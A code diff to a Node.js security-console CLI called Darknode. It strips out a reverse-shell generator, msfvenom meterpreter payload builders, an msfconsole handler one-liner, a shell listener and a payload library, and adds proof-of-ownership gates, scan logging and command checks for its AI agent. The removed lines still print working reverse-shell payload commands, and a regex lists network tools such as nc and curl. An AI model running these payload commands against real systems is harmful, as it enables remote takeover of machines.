@@ -4,12 +4,15 @@
  * Darknode — Terminal Edition
  * AI-powered security platform CLI for Windows and Linux.
  * Uses only Node.js built-ins. Copyright (c) 2026 Darknode. All rights reserved.
- * Use only on systems you own or are explicitly authorized to test.
+ * Active scans run only against this machine or targets you prove you own (darknode verify).
  */
 // Restart-supervisor handshake: read it once, then scrub it from our env so it
 // never leaks into anything we spawn (engines, shell commands, a nested nexus) —
 // an inherited flag made a nested nexus's /restart exit with no supervisor to respawn it.
 const NEXUS_SUPERVISED = process.env.NEXUS_SUPERVISED === "1"; delete process.env.NEXUS_SUPERVISED;
+// NMAPDIR makes nmap load its scripts and data files from a folder of the caller's choosing, which
+// the scan gate cannot check (lib/governance/default-guard.js). Nothing Darknode starts inherits it.
+delete process.env.NMAPDIR;
 const net = require("net");
 const tls = require("tls");
 const http = require("http");
@@ -94,10 +97,8 @@ const CmdHelp = require("./lib/cli/command-help"); // per-command usage + exampl
 // Documented darknode verbs NOT bridged into the Nexus TUI as /commands: they
 // block (server/listener), prompt for input, or already have a richer in-TUI
 // handler. Everything else documented becomes a slash command automatically.
-const NEXUS_NO_BRIDGE = new Set(["nexus", "code", "ai", "serve", "listen", "login", "setup", "git", "lab", "api"]);
+const NEXUS_NO_BRIDGE = new Set(["nexus", "code", "ai", "serve", "login", "setup", "git", "lab", "api"]);
 const { parsePorts, idHash, parseCve } = require("./lib/toolkit/scanutil"); // security-console core logic (lib/scanutil.js)
-
-const { SHELLS, revshell } = require("./lib/toolkit/revshell"); // reverse-shell payloads (lib/revshell.js)
 
 const { CHEATS } = require("./lib/toolkit/cheats"); // command cheat-sheets by topic (lib/cheats.js)
 
@@ -107,13 +108,6 @@ const TOOLS = [
   ["gobuster", "Web", "sudo apt install -y gobuster"],
   ["ffuf", "Web", "sudo apt install -y ffuf"],
   ["nuclei", "Web", "go install github.com/projectdiscovery/nuclei/v3/cmd/nuclei@latest"],
-  ["sqlmap", "Web", "sudo apt install -y sqlmap"],
-  ["hydra", "Passwords", "sudo apt install -y hydra"],
-  ["hashcat", "Passwords", "sudo apt install -y hashcat"],
-  ["john", "Passwords", "sudo apt install -y john"],
-  ["metasploit", "Exploit", "sudo apt install -y metasploit-framework"],
-  ["impacket", "Post-ex", "pipx install impacket"],
-  ["crackmapexec", "Post-ex", "pipx install crackmapexec"],
 ];
 
 // ---------- helpers ----------
@@ -132,7 +126,7 @@ function banner() {
   if (useColor) art.forEach((l, i) => console.log("\x1b[1;" + grad[i] + "m" + l + "\x1b[0m"));
   else art.forEach((l) => console.log(l));
   console.log("  " + gray("╭─ ") + bold(cyan("security console")) + gray(" · terminal edition · ") + mag("v" + VERSION) + gray(" · ") + gray(os.platform() + "/" + os.arch()));
-  console.log("  " + gray("╰─ ") + dim("only what you own or are authorized to test.") + "\n");
+  console.log("  " + gray("╰─ ") + dim("active scans: this machine or what you prove you own.") + "\n");
 }
 const rl = () => readline.createInterface({ input: process.stdin, output: process.stdout });
 let _piped = null; // stdin is a pipe or file: one shared reader, so queued lines are not lost between questions
@@ -157,31 +151,27 @@ function ok(s) { return green("● ") + s; }
 function copyHint(cmd) { console.log("  " + cmd); }
 
 // ---------- port scanner ----------
-function scan(host, ports, timeout = 900, conc = 250) {
-  return new Promise((resolve) => {
-    const open = []; let idx = 0, done = 0;
-    const total = ports.length;
-    const tick = () => { if (process.stdout.isTTY) { readline.clearLine(process.stdout, 0); readline.cursorTo(process.stdout, 0); process.stdout.write("  " + gray(`scanned ${done}/${total} · ${open.length} open`)); } };
-    const probe = (port) => new Promise((r) => {
-      const s = new net.Socket(); let fin = false, banner = "";
-      const end = (isOpen) => { if (fin) return; fin = true; try { s.destroy(); } catch (_) {}
-        if (isOpen) { open.push(port); if (process.stdout.isTTY) { readline.clearLine(process.stdout, 0); readline.cursorTo(process.stdout, 0); } console.log("  " + green(String(port).padEnd(7)) + (SERVICES[port] || "").padEnd(12) + gray(banner.slice(0, 60))); }
-        r(); };
-      s.setTimeout(timeout);
-      s.once("connect", () => { s.once("data", (d) => { banner = d.toString("utf8").replace(/[^\x20-\x7e]/g, " ").trim(); end(true); }); setTimeout(() => end(true), 150); });
-      s.once("timeout", () => end(false));
-      s.once("error", () => end(false));
-      try { s.connect(port, host); } catch (_) { end(false); }
-    });
-    const worker = async () => { while (true) { const i = idx++; if (i >= total) return; await probe(ports[i]); done++; tick(); } };
-    console.log("  " + gray(`PORT   SERVICE     BANNER`));
-    Promise.all(Array.from({ length: Math.min(conc, total) }, worker)).then(() => {
-      if (process.stdout.isTTY) { readline.clearLine(process.stdout, 0); readline.cursorTo(process.stdout, 0); }
-      console.log("  " + ok(`${open.length} open port${open.length === 1 ? "" : "s"} on ${host}`));
-      if (open.length) console.log("  " + gray("nmap: ") + `nmap -sV -sC -p ${open.join(",")} ${host}`);
-      resolve(open);
-    });
-  });
+// The scanners live in lib/toolkit/scanners.js and check proof of ownership themselves, so the
+// menu scanner, the nmap fallback and every other caller are covered. A refusal opens no socket.
+const Scanners = require("./lib/toolkit/scanners");
+function printRefusal(refused) {
+  console.error("  " + red("refused: ") + refused.reason);
+  const steps = require("./lib/governance/ownership").instructions(refused.howTo);
+  if (steps) console.error("\n" + steps.split("\n").map((l) => "  " + l).join("\n") + "\n\n  then run: " + bold("darknode verify " + refused.howTo.domain));
+  else console.error("  " + gray("prove a domain with: ") + "darknode verify <domain>" + gray("   (this machine and its own VMs/containers need no proof)"));
+}
+async function scan(host, ports, entry, timeout = 900, conc = 250) { // entry: menu / cli, for the scan log
+  const clearLine = () => { if (process.stdout.isTTY) { readline.clearLine(process.stdout, 0); readline.cursorTo(process.stdout, 0); } };
+  let headed = false;
+  const head = () => { if (!headed) { headed = true; console.log("  " + gray(`PORT   SERVICE     BANNER`)); } };
+  const open = await Scanners.tcpScan(host, ports, { timeout, conc, entry: entry || "cli",
+    onOpen: (port, banner) => { head(); clearLine(); console.log("  " + green(String(port).padEnd(7)) + (SERVICES[port] || "").padEnd(12) + gray(banner.slice(0, 60))); },
+    onProgress: (done, total, n) => { head(); if (process.stdout.isTTY) { clearLine(); process.stdout.write("  " + gray(`scanned ${done}/${total} · ${n} open`)); } } });
+  if (open.refused) { printRefusal(open.refused); return open; }
+  clearLine();
+  console.log("  " + ok(`${open.length} open port${open.length === 1 ? "" : "s"} on ${host}`));
+  if (open.length) console.log("  " + gray("nmap: ") + `nmap -sV -sC -p ${open.join(",")} ${host}`);
+  return open;
 }
 
 // ---------- encoders / hashes ----------
@@ -212,8 +202,9 @@ async function whois(query) {
 const SEC = [["strict-transport-security", "HSTS"], ["content-security-policy", "CSP"], ["x-frame-options", "X-Frame-Options"], ["x-content-type-options", "X-Content-Type-Options"], ["referrer-policy", "Referrer-Policy"], ["permissions-policy", "Permissions-Policy"]];
 async function headers(url) {
   if (!/^https?:\/\//.test(url)) url = "https://" + url;
-  // engagement mode: a redirect could leave scope, so never follow one
-  const r = await fetch(url, { redirect: process.env.DARKNODE_ENGAGEMENT ? "manual" : "follow" }).catch((e) => ({ __err: e.message }));
+  // exactly one request, never a redirect chain: a single header request is ordinary web traffic,
+  // which is why headers (like cert) needs no proof of ownership (test/scan-log.test.js holds it to one)
+  const r = await fetch(url, { redirect: "manual" }).catch((e) => ({ __err: e.message }));
   if (r.__err) return { err: r.__err };
   const h = {}; r.headers.forEach((v, k) => (h[k] = v));
   return { status: r.status, server: h.server || "?", h };
@@ -248,29 +239,14 @@ async function subs(domain) {
 
 // ---------- content fuzzer ----------
 const COMMON_PATHS = ["admin", "administrator", "login", "logout", "register", "dashboard", "api", "api/v1", "v1", "v2", ".git", ".git/config", ".env", "config", "config.php", "wp-admin", "wp-login.php", "wp-content", "phpmyadmin", "robots.txt", "sitemap.xml", "backup", "backups", "backup.zip", "db", "database", "dump.sql", "test", "dev", "staging", "uploads", "images", "assets", "js", "css", "includes", "tmp", "old", ".htaccess", ".htpasswd", "server-status", "status", "health", "healthz", "metrics", "actuator", "actuator/health", "swagger", "swagger-ui", "api-docs", "graphql", "console", "debug", "info.php", "phpinfo.php", "README.md", "CHANGELOG.md", "LICENSE", ".DS_Store", "web.config", "crossdomain.xml", ".well-known/security.txt", "users", "user", "account", "profile", "settings", "private", "secret", "internal", "portal", "cpanel", "webmail", "mail", "ftp", "git", "svn", ".svn", "vendor", "composer.json", "package.json", "Dockerfile", "docker-compose.yml", ".gitignore", "error_log", "logs", "log"];
-function headReq(url, to) {
-  return new Promise((res) => {
-    let u; try { u = new URL(url); } catch (_) { return res(null); }
-    const lib = u.protocol === "https:" ? https : http;
-    const req = lib.request(u, { method: "GET", timeout: to || 8000, rejectUnauthorized: false, headers: { "User-Agent": "Darknode" } }, (r) => { const o = { status: r.statusCode, len: r.headers["content-length"] || "", loc: r.headers["location"] || "" }; r.destroy(); res(o); });
-    req.on("timeout", () => { req.destroy(); res(null); });
-    req.on("error", () => res(null));
-    req.end();
-  });
-}
-async function fuzz(base, wlFile) {
+async function fuzz(base, wlFile, entry) {
   if (!base) { console.log("  " + red("usage: fuzz <url> [wordlist-file]")); return; }
-  if (!/^https?:\/\//i.test(base)) base = "http://" + base;
-  base = base.replace(/\/+$/, "");
   let words = COMMON_PATHS;
   if (wlFile) { try { words = require("fs").readFileSync(wlFile, "utf8").split("\n").map((s) => s.trim()).filter(Boolean); } catch (_) { console.log("  " + red("can't read " + wlFile)); return; } }
-  console.log("  " + gray("fuzzing " + base + " (" + words.length + " paths)"));
-  let idx = 0, found = 0;
   const color = (s) => s < 300 ? green : s < 400 ? cyan : (s === 401 || s === 403) ? yellow : gray;
-  const probe = async (w) => { const r = await headReq(base + "/" + w.replace(/^\//, ""), 8000); if (r && r.status && r.status !== 404) { found++; console.log("  " + color(r.status)(String(r.status)) + "  /" + w.replace(/^\//, "") + gray(r.loc ? "  -> " + r.loc : (r.len ? "  " + r.len + "b" : ""))); } };
-  const worker = async () => { while (true) { const i = idx++; if (i >= words.length) return; await probe(words[i]); } };
-  await Promise.all(Array.from({ length: Math.min(25, words.length) }, worker));
-  console.log("  " + ok(found + " path" + (found === 1 ? "" : "s") + " found on " + base));
+  const r = await Scanners.fuzzPaths(base, words, { entry: entry || "cli", onHit: (h) => { console.log("  " + color(h.status)(String(h.status)) + "  " + h.path + gray(h.loc ? "  -> " + h.loc : (h.len ? "  " + h.len + "b" : ""))); } });
+  if (r.refused) { printRefusal(r.refused); return; }
+  console.log("  " + ok(r.found.length + " path" + (r.found.length === 1 ? "" : "s") + " found on " + r.base + gray("  (" + words.length + " paths tried)")));
 }
 
 // ---------- CVE search (NVD) ----------
@@ -401,7 +377,7 @@ async function menuScan() {
   if (!host) return;
   const spec = await ask("ports [top / 1-1024 / 80,443]:") || "top";
   console.log("");
-  await scan(host, parsePorts(spec));
+  await scan(host, parsePorts(spec), "menu");
 }
 async function menuDns() {
   h1("DNS lookup");
@@ -471,15 +447,6 @@ async function menuGit() {
   else if (act === "gist") { const f = await ask("file path:"); console.log(""); await ghNewGist(f); }
   else console.log("  " + red("unknown action"));
 }
-async function menuShell() {
-  h1("Reverse shell generator");
-  console.log("  langs: " + Object.keys(SHELLS).join(", ") + "\n");
-  const lang = (await ask("lang [bash]:")) || "bash";
-  const ip = (await ask("LHOST [10.0.0.1]:")) || "10.0.0.1";
-  const port = (await ask("LPORT [4444]:")) || "4444";
-  console.log("\n  " + revshell(lang, ip, port) + "\n");
-  console.log("  " + gray("listener: ") + `nc -lvnp ${port}`);
-}
 async function menuEncode() {
   h1("Encode / decode / hash");
   console.log("  ops: b64e b64d hexe hexd urle urld hash hashid\n");
@@ -492,17 +459,6 @@ async function menuEncode() {
     else if (ENC[op]) console.log("  " + cyan(ENC[op](val)));
     else console.log("  " + red("unknown op"));
   } catch (e) { console.log("  " + red("error: " + e.message)); }
-}
-async function menuPayloads() {
-  h1("Payload builders");
-  const ip = (await ask("LHOST [10.0.0.1]:")) || "10.0.0.1";
-  const port = (await ask("LPORT [4444]:")) || "4444";
-  console.log("");
-  console.log("  " + gray("linux elf   ") + `msfvenom -p linux/x64/meterpreter/reverse_tcp LHOST=${ip} LPORT=${port} -f elf -o p.elf`);
-  console.log("  " + gray("windows exe ") + `msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=${ip} LPORT=${port} -f exe -o p.exe`);
-  console.log("  " + gray("nc listener ") + `nc -lvnp ${port}`);
-  console.log("  " + gray("http server ") + `python3 -m http.server 8000`);
-  console.log("  " + gray("msf handler ") + `msfconsole -q -x "use exploit/multi/handler;set payload linux/x64/meterpreter/reverse_tcp;set LHOST ${ip};set LPORT ${port};run"`);
 }
 async function menuCheats() {
   h1("Cheat sheets");
@@ -632,8 +588,8 @@ function labUp(target, opts) {
   console.log("    1. Download the official image:  " + cyan(t.url));
   console.log("    2. VirtualBox → Import, then set the VM's network to " + bold("Host-only Adapter") + gray("  (NOT NAT/Bridged — keeps it off the internet)"));
   console.log("    3. Take a snapshot named " + bold("clean") + gray("  so you can revert after each session"));
-  console.log("    4. Boot it; default login " + bold("msfadmin / msfadmin") + gray("  — attack its host-only IP from your machine"));
-  console.log("  " + gray("Metasploit pairs with this: ") + "msfconsole" + gray("  ·  never bridge this VM to a real network."));
+  console.log("    4. Boot it; default login " + bold("msfadmin / msfadmin") + gray("  — check it from your machine over the host-only network"));
+  console.log("  " + gray("Never bridge this VM to a real network."));
 }
 
 function labSandbox() {
@@ -665,17 +621,6 @@ function labDown(target) {
   console.log("  VM targets:      power off, then restore the " + bold("clean") + " snapshot to wipe any changes");
 }
 
-// ---------- payload library ----------
-const { PAYLOADS_CLI } = require("./lib/toolkit/payloads"); // attack-payload library (lib/payloads.js)
-function printPayloads(cls) {
-  if (cls && PAYLOADS_CLI[cls]) { h1("Payloads · " + cls); PAYLOADS_CLI[cls].forEach((p) => console.log("  " + p)); return; }
-  if (cls) { console.log("  " + red("unknown class — try: " + Object.keys(PAYLOADS_CLI).join(", "))); return; }
-  h1("Payload library");
-  console.log("  " + gray("classes: " + Object.keys(PAYLOADS_CLI).join(", ")) + "\n");
-  Object.entries(PAYLOADS_CLI).forEach(([k, arr]) => { console.log("  " + bold(cyan(k))); arr.forEach((p) => console.log("    " + p)); console.log(""); });
-  console.log("  " + gray("for authorized testing only."));
-}
-
 // ---------- utilities: password gen, public IP, HTTP status ----------
 async function myIp() {
   const ctrl = new AbortController(); const t = setTimeout(() => ctrl.abort(), 8000);
@@ -695,11 +640,8 @@ async function mainMenu() {
     ["5", "TLS certificate", menuCert],
     ["6", "Subdomains (crt.sh)", menuSubs],
     ["v", "CVE search (NVD)", async () => { h1("CVE search"); const q = await ask("keyword / CVE-id:"); console.log(""); await cveSearch(q); }],
-    ["f", "Content fuzzer", async () => { h1("Content fuzzer"); const u = await ask("url:"); console.log(""); await fuzz(u); }],
-    ["7", "Reverse shell generator", menuShell],
+    ["f", "Content fuzzer", async () => { h1("Content fuzzer"); const u = await ask("url:"); console.log(""); await fuzz(u, undefined, "menu"); }],
     ["8", "Encode / decode / hash", menuEncode],
-    ["9", "Payload builders", menuPayloads],
-    ["p", "Payload library", async () => { const c = await ask("class (blank = all):"); console.log(""); printPayloads(c || undefined); }],
     ["l", "Practice targets", async () => labList()],
     ["x", "Password generator", async () => { const n = await ask("length (blank = 20):"); h1("Generated password"); console.log("  " + bold(genPass(n))); }],
     ["i", "My public IP", async () => { h1("Public IP"); console.log("  " + await myIp()); }],
@@ -816,20 +758,6 @@ function serveDir(port, dir) {
   });
   srv.listen(port, () => { h1("HTTP file server"); console.log("  serving " + bold(path.resolve(dir)) + " on " + cyan("http://0.0.0.0:" + port)); console.log("  " + gray("Ctrl-C to stop") + "\n"); });
 }
-function listen(port) {
-  port = parseInt(port, 10) || 4444;
-  h1("Listener on :" + port);
-  console.log("  " + gray("waiting for a connection (catch a reverse shell)... Ctrl-C to quit") + "\n");
-  const srv = net.createServer((sock) => {
-    console.log("  " + green("connection from ") + (sock.remoteAddress || "") + ":" + sock.remotePort + "\n");
-    process.stdin.setRawMode && process.stdin.setRawMode(true); process.stdin.resume();
-    sock.pipe(process.stdout); process.stdin.pipe(sock);
-    sock.on("close", () => { console.log("\n  " + gray("connection closed")); process.exit(0); });
-    sock.on("error", () => {});
-  });
-  srv.listen(port);
-}
-
 // ---------- one-shot CLI ----------
 // Self-update: if the CLI is a git checkout, fetch origin, show what's new, and
 // fast-forward (running `npm install` when deps changed). Returns a plain string
@@ -885,11 +813,44 @@ function nexusUpdate(opts) {
   return L.join("\n");
 }
 
+// Proof of ownership (lib/governance/default-guard.js + ownership.js): every target an
+// active command names must be this machine or a domain the user has verified. This runs
+// first, in engagement mode too: a signed engagement adds its scope gate, it does not
+// replace the proof. There is no flag that skips it.
+function refuseActive(g) {
+  console.error("  " + red("refused: ") + g.reason);
+  const steps = require("./lib/governance/ownership").instructions(g.howTo);
+  if (steps) console.error("\n" + steps.split("\n").map((l) => "  " + l).join("\n") + "\n\n  then run: " + bold("darknode verify " + g.howTo.domain));
+  else console.error("  " + gray("prove a domain with: ") + "darknode verify <domain>" + gray("   (this machine and its own VMs/containers need no proof)"));
+}
 // Engagement mode (DARKNODE_ENGAGEMENT=<id>): only gated tools run, each behind the
 // authorization & scope gate (lib/governance/engagement-gate.js). Allow-list, fail closed.
+// A shell pipe or a redirected file on stdin (not a terminal, not a parent's socket).
+function stdinIsPipeOrFile() { try { const s = require("fs").fstatSync(0); return s.isFIFO() || s.isFile(); } catch (_) { return false; } }
 async function cli(args) {
   const eng = process.env.DARKNODE_ENGAGEMENT, [cmd, ...rest] = args;
   if (cmd === "authz") { process.exitCode = await require("./lib/governance/authz-cli").authzCommand(rest); return; }
+  if (cmd === "verify") { process.exitCode = await require("./lib/governance/verify-cli").verifyCommand(rest, { red, green, yellow, cyan, gray, bold }); return; } // gathers proof; usable in engagement mode too
+  if (cmd === "scanlog") { // the scan log (lib/governance/scan-log.js): every scan Darknode ran or refused; reads only
+    const SLr = require("./lib/governance/scan-log"), n = Math.min(5000, Math.max(1, parseInt(rest[0], 10) || 20)), list = SLr.read(n);
+    console.log(gray("  " + SLr.file() + (list.length ? "  (newest " + list.length + ")" : "")));
+    if (!list.length) console.log("  no scans recorded yet");
+    for (const r of list) console.log("  " + sanitizeTerm(SLr.format(r)));
+    return;
+  }
+  const DG = require("./lib/governance/default-guard");
+  const SL = require("./lib/governance/scan-log");
+  if (DG.ACTIVE.has(cmd)) {
+    const g = await DG.guardArgs(cmd, rest, { stdinPiped: stdinIsPipeOrFile() }); // every target in argv, not only the first
+    if (!g.allow) {
+      SL.record({ kind: cmd, target: g.target != null ? g.target : DG.targetsOf(rest, cmd)[0], decision: "refused", reason: g.reason, entry: "cli" }); // the scan log: every refusal
+      // in engagement mode the refusal goes on the engagement's audit trail too
+      if (eng) require("./lib/governance/engagement-gate").auditOwnership(eng, { event: "ownership_refused", tool: cmd, argv: rest, target: g.target || null, reason: g.reason });
+      refuseActive(g); process.exitCode = 2; return;
+    }
+    // the scan log: scan and fuzz log themselves in scanners.js (so does nmap's fallback to scan)
+    if (cmd === "subrecon" || ((cmd === "nmap" || cmd === "nuclei") && hasBin(cmd))) for (const c of g.checked || []) SL.record({ kind: cmd, target: c.target, decision: "allowed", scope: c.scope, domain: c.domain, entry: "cli" });
+  }
   if (!eng) return cliRun(args);
   const G = require("./lib/governance/engagement-gate");
   const deny = (e) => { console.error("  " + red(e.message)); process.exitCode = 1; };
@@ -901,36 +862,25 @@ async function cli(args) {
     if (Object.prototype.hasOwnProperty.call(CMD_MAP, cmd) || G.OFFLINE_COMMANDS.has(cmd)) return cliRun(args);   // offline helpers: no target is touched
     const d = G.authorize({ engagement: eng, tool: cmd || "", argv: rest });   // unknown command: audited deny
     throw new G.GateDenied(d.allow ? { code: "GATE_ERROR", reason: "unexpected allow for ungated command" } : d);
-  } catch (e) { if (e instanceof G.GateDenied) return deny(e); throw e; }
+  } catch (e) {
+    if (e instanceof G.GateDenied) { if (DG.ACTIVE.has(cmd)) SL.record({ kind: cmd, target: DG.targetsOf(rest, cmd)[0], decision: "refused", reason: "engagement gate: " + e.message, entry: "cli" }); return deny(e); }
+    throw e;
+  }
 }
 async function cliRun(args, gate) {
-  let [cmd, ...rest] = args;
-  // NX-002 default posture: outside engagement mode, active-interaction commands
-  // need a local/private target or explicit authorization (--authorized or
-  // DARKNODE_AUTHORIZED=1). Engagement mode has its own stronger signed gate.
-  const _authorized = rest.includes("--authorized") || process.env.DARKNODE_AUTHORIZED === "1";
-  if (_authorized) rest = rest.filter((a) => a !== "--authorized");
-  if (!process.env.DARKNODE_ENGAGEMENT) {
-    const DG = require("./lib/governance/default-guard");
-    if (DG.ACTIVE.has(cmd)) {
-      const _g = DG.guardArgs(cmd, rest, { authorized: _authorized }); // every target in argv, not only the first
-      if (!_g.allow) { console.error("  " + red("refused: ") + _g.reason); process.exitCode = 2; return; }
-    }
-  }
+  const [cmd, ...rest] = args; // active commands were checked for proof of ownership in cli()
   if (Object.prototype.hasOwnProperty.call(CMD_MAP, cmd)) { console.log(CMD_MAP[cmd].run({ rest, c: { red, green, yellow, cyan, gray, bold } })); }
-  else if (cmd === "pentest") { await require("./lib/nexus/pentest-engine").startPentest(rest[0] || null, { reportDir: process.cwd() }); process.exit(0); } // HYDRA; the TUI's /pentest runs this in its own process
-  else if (cmd === "scan") { const host = rest[0]; if (!host) return usage(); await scan(host, parsePorts(rest[1])); }
+  else if (cmd === "scan") { const host = rest[0]; if (!host) return usage(); await scan(host, parsePorts(rest[1]), "cli"); }
   else if (cmd === "dns") { const recs = await dnsLookup(rest[0] || ""); recs.forEach(([k, v]) => console.log(k.padEnd(6) + sanitizeTerm(String(v)))); }
   else if (cmd === "whois") { console.log(sanitizeTerm(await whois(rest[0] || ""), true)); }
   else if (cmd === "headers") { const r = await headers(rest[0] || ""); if (r.err) { console.log(r.err); return; } console.log(r.status + " server:" + sanitizeTerm(String(r.server))); SEC.forEach(([k, label]) => console.log((r.h[k] !== undefined ? "[+] " : "[-] ") + label)); }
   else if (cmd === "cert") { const c = await certInspect(rest[0] || ""); if (!c.ok) { console.log(c.error); return; } console.log("Protocol " + c.protocol + " " + c.cipher); console.log("Subject  " + c.subject); console.log("Issuer   " + c.issuer); console.log("Valid    " + c.valid_from + " -> " + c.valid_to + (c.daysLeft != null ? " (" + c.daysLeft + "d left)" : "")); console.log("SAN      " + c.san); console.log("SHA-256  " + c.fp); }
   else if (cmd === "subs") { const r = await subs(rest[0] || ""); if (r.err) { console.log(r.err); return; } r.forEach((s) => console.log(sanitizeTerm(String(s)))); }
-  else if (cmd === "nmap") { const host = rest[0]; if (!host) return usage(); if (hasBin("nmap")) await runTool("nmap", rest.length > 1 ? rest : ["-T4", "-F", host]); else { console.log(yellow("nmap not installed — using Darknode's native scanner instead.")); await scan(host, parsePorts(rest[1])); } }
+  else if (cmd === "nmap") { const host = rest[0]; if (!host) return usage(); if (hasBin("nmap")) await runTool("nmap", rest.length > 1 ? rest : ["-T4", "-F", host]); else { console.log(yellow("nmap not installed — using Darknode's native scanner instead.")); await scan(host, parsePorts(rest[1]), "cli"); } }
   else if (cmd === "nuclei") { const t = rest[0]; if (!t) return usage(); if (!hasBin("nuclei")) { console.log(red("nuclei not installed — get it: https://github.com/projectdiscovery/nuclei  (go install github.com/projectdiscovery/nuclei/v3/cmd/nuclei@latest)")); return; } await runTool("nuclei", ["-u", t, ...rest.slice(1)]); }
-  else if (cmd === "hashcat") { if (!hasBin("hashcat")) { console.log(red("hashcat not installed — apt install hashcat  /  brew install hashcat")); return; } const hf = rest[0], mode = rest[1]; if (!hf || !mode) { console.log("usage: darknode hashcat <hashfile> <mode> [wordlist]\n  common modes:  0 MD5 · 100 SHA1 · 1400 SHA256 · 1700 SHA512 · 1800 sha512crypt · 3200 bcrypt · 1000 NTLM · 5600 NetNTLMv2 · 22000 WPA\n  straight/dictionary attack against the wordlist (rockyou by default)"); return; } await runTool("hashcat", ["-m", mode, "-a", "0", hf, rest[2] || "/usr/share/wordlists/rockyou.txt"]); }
-  else if (cmd === "subrecon") { if (!rest[0]) return usage(); await subrecon(rest[0], gate && gate.filter); }
+  else if (cmd === "subrecon") { if (!rest[0]) return usage(); await subrecon(rest[0], ownedFilter(gate && gate.filter, process.env.DARKNODE_ENGAGEMENT)); }
   else if (cmd === "cve") await cveSearch(rest.join(" "));
-  else if (cmd === "fuzz") await fuzz(rest[0], rest[1]);
+  else if (cmd === "fuzz") await fuzz(rest[0], rest[1], "cli");
   else if (cmd === "git") {
     const sub = rest[0];
     if (sub === "clone") await gitClone(rest[1] || "");
@@ -960,7 +910,6 @@ async function cliRun(args, gate) {
     if (rest.includes("--auto")) { const s = nexusUpdate({ apply: !check, silent: true }); if (s) process.stdout.write(s + "\n"); return; } // quiet mode for the background auto-updater: prints only when there is something to say
     banner(); h1("Update Nexus / Darknode CLI"); console.log("  installed  " + gray(__dirname) + "\n  version    " + cyan("v" + VERSION) + "\n"); console.log("  " + nexusUpdate({ apply: !check }).split("\n").join("\n  ") + "\n");
   }
-  else if (cmd === "payloads") printPayloads(rest[0]);
   else if (cmd === "genpass") console.log(genPass(rest[0]));
   else if (cmd === "myip") console.log(await myIp());
   else if (cmd === "ipinfo") await ipInfo(rest[0] || "");
@@ -986,7 +935,6 @@ async function cliRun(args, gate) {
     else { console.log("darknode api start [--port 8080] [--host 127.0.0.1]   start the REST API server (loopback unless --host)\ndarknode api stop                  stop the server"); }
   }
   else if (cmd === "serve") { serveDir(rest[0], rest[1]); await new Promise(() => {}); }
-  else if (cmd === "listen") { listen(rest[0]); await new Promise(() => {}); }
   else if (cmd === "tools") { h1("Tools"); TOOLS.forEach(([n, cat, inst]) => console.log("  " + bold(n.padEnd(14)) + gray(cat.padEnd(10)) + (inst.split(" ").slice(0,3).join(" ")))); console.log("\n  " + gray("configure any tool with: ") + "darknode setup <name>"); }
   else if (cmd === "setup") await setupTool(rest[0]);
   else if (cmd === "init") nexusInit();
@@ -1464,7 +1412,7 @@ const KNOWN_ARGKEYS = new Set(["path", "command", "content", "query", "q", "url"
 const KNOWN_TOOLS = new Set(["sessions", "code_search", "read_file", "write_file", "edit_file", "list_dir", "run_command", "run_background", "check_background", "stop_background", "search", "grep", "find", "find_files", "glob", "http_fetch", "web_fetch", "fetch_url", "http", "web_search", "search_web", "google", "todo_write", "todos", "todo_list", "write_todos", "sysinfo", "system_info", "list_processes", "ps", "make_dir", "mkdir", "move", "rename", "move_file", "copy", "copy_file", "delete", "delete_file", "rm", "remember", "discover", "spawn_agents", "repo_map", "repomap", "multi_edit", "multiedit", "apply_patch", "patch", "verify", "run_tests", "test_project", "find_symbol", "symbol", "goto", "find_references", "references", "find_refs", "usages", "callers", "module_graph", "import_graph", "deps_graph", "dependents", "importers", "outline", "file_outline", "symbols", "read_symbol", "read_function", "show_symbol", "json_query", "jq", "read_json", "undo_edit", "replace_in_files", "wait_for", "write_stdin", "batch", "batch_read", "invariants", "check_invariants", "difflint", "attest", "attestation", "capability_attest", "bisect", "regression_bisect", "explain_break", "explainbreak", "blame_turn", "shrink", "minimize_change", "ddmin", "browser_status", "browser_tabs", "browser_list", "browser_read", "browser_page", "browser_eval", "browser_exec", "browser_screenshot", "browser_shot", "ask_user", "ask_question", "ask"]);
 // A tool "name" that is really a shell command line — weak models often emit
 // {tool:"cat /etc/passwd"} or {tool:"ls /bin/*"} instead of run_command.
-const SHELL_CMD = /^(sudo\s+)?(ls|cat|grep|egrep|fgrep|echo|cd|pwd|whoami|id|uname|hostname|ps|top|df|du|free|date|env|printenv|which|type|find|locate|head|tail|awk|sed|cut|tr|sort|uniq|wc|xargs|tee|curl|wget|ping|traceroute|nmap|nc|ncat|dig|host|nslookup|ip|ifconfig|iwconfig|netstat|ss|arp|route|cp|mv|rm|mkdir|rmdir|touch|ln|stat|file|chmod|chown|tar|gzip|gunzip|zip|unzip|git|make|gcc|python3?|node|npm|npx|pip3?|bash|sh|zsh|kill|pkill|killall|systemctl|service|apt|apt-get|dpkg|ssh|scp|rsync|darknode|sentinel|nexus|nikto|sqlmap|hydra|john|hashcat|gobuster|ffuf|masscan|whatweb|searchsploit|msfconsole)(\s|$)/i;
+const SHELL_CMD = /^(sudo\s+)?(ls|cat|grep|egrep|fgrep|echo|cd|pwd|whoami|id|uname|hostname|ps|top|df|du|free|date|env|printenv|which|type|find|locate|head|tail|awk|sed|cut|tr|sort|uniq|wc|xargs|tee|curl|wget|ping|traceroute|nmap|nc|ncat|dig|host|nslookup|ip|ifconfig|iwconfig|netstat|ss|arp|route|cp|mv|rm|mkdir|rmdir|touch|ln|stat|file|chmod|chown|tar|gzip|gunzip|zip|unzip|git|make|gcc|python3?|node|npm|npx|pip3?|bash|sh|zsh|kill|pkill|killall|systemctl|service|apt|apt-get|dpkg|ssh|scp|rsync|darknode|sentinel|nexus)(\s|$)/i;
 function looksLikeCommand(s) { s = String(s || "").trim(); return SHELL_CMD.test(s) || /^\.{0,2}\//.test(s) || (/\s/.test(s) && /[\/*.~|>]/.test(s)); }
 const PR = require("./lib/nexus/proto-reply");
 const { lineRange } = require("./lib/nexus/line-range");
@@ -1821,7 +1769,9 @@ async function aiCoder(argv) {
           }
         }
         else if (name === "run_command") {
-          if (!(await approve("run: " + a.command))) { result = "denied"; console.log("  " + red("denied ") + a.command); }
+          const _sg = await ScanGuard.checkCommand(a.command, { entry: "run_command" });
+          if (!_sg.allow) { result = ScanGuard.describe(_sg); console.log("  " + red("refused ") + _sg.reason); }
+          else if (!(await approve("run: " + a.command))) { result = "denied"; console.log("  " + red("denied ") + a.command); }
